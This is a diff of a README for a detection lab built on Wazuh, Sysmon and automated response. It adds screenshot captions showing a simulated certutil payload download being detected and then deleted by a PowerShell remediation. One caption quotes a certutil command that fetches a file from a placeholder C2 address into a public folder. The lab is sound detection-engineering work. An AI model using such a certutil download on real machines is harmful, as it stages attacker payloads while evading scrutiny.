@@ -46,10 +46,14 @@ wazuh-sysmon-soar-lab/
 ├── docs/
 │   ├── architecture.md            # Detailed lab topology & networking
 │   └── deployment.md              # Wazuh agent / Sysmon / Active Response setup
-├── evidence/                      # Proof-of-execution screenshots (gitignored placeholders)
+├── evidence/                      # Proof-of-execution screenshots
 │   ├── finding.png
 │   ├── monitor-trigger.png
-│   └── powershell-remediation.png
+│   ├── powershell-remediation.png
+│   ├── cmd-certutil-executed.png
+│   ├── http-server-200.png
+│   ├── testpath-before-remediation.png
+│   └── creating-remediation-ps1.png
 └── .gitignore
 ```
 
@@ -247,20 +251,34 @@ The `.cmd` wrapper (`scripts/remediate-certutil.cmd`) launches PowerShell with `
 
 ---
 
-## Proof of Execution / Evidence Placeholders
+## Proof of Execution
 
-End-to-end execution was confirmed. Screenshots live under `evidence/`.
+End-to-end execution was confirmed with captured evidence under `evidence/`.
+
+### Core evidence
 
 ![High Severity Finding](evidence/finding.png)
-*Wazuh Dashboard showing the high severity certutil finding (normalized into WCS `wazuh-findings-v5-system-activity`).*
+*Wazuh Dashboard high-severity findings table showing the `certutil` Sysmon "File downloaded" event at high severity, normalized into WCS `wazuh-findings-v5-system-activity`.*
 
 ![Active Response Trigger](evidence/monitor-trigger.png)
-*Wazuh Active Response Monitor (`Certutil-Active-Response`) firing the `Trigger-Certutil-Remediation` trigger.*
+*Wazuh Dashboard showing the Active Response Monitor firing — `Triggers (1): Trigger-Certutil-Remediation` and the red "Triggered" history bar.*
 
 ![Payload Deleted Verification](evidence/powershell-remediation.png)
-*PowerShell remediation output: `C:\Users\Public\staged_payload.txt` deleted — `Test-Path` returned `False`, containment action logged to `active-responses.log`.*
+*Administrator PowerShell after automated remediation — `Test-Path C:\Users\Public\staged_payload.txt` returns `False`, confirming the staged payload was deleted.*
 
-> Note: `evidence/` contains only a `.gitkeep` placeholder in this repository. Add your captured screenshots at the paths above to complete the proof of execution.
+### Supporting evidence
+
+![certutil command executed](evidence/cmd-certutil-executed.png)
+*Windows `cmd.exe` running `certutil.exe -urlcache -split -f http://<C2_IP>:8888/payload.txt C:\Users\Public\staged_payload.txt` and completing successfully.*
+
+![HTTP server 200](evidence/http-server-200.png)
+*Ubuntu Wazuh-server Python HTTP server showing `GET /payload.txt` → `200 OK` (the C2 file fetch).*
+
+![Test-Path before remediation](evidence/testpath-before-remediation.png)
+*PowerShell before remediation — `Test-Path` returns `True` (payload still present).*
+
+![Creating remediation script](evidence/creating-remediation-ps1.png)
+*PowerShell creating `remediate-certutil.ps1`.*
 
 ---
 
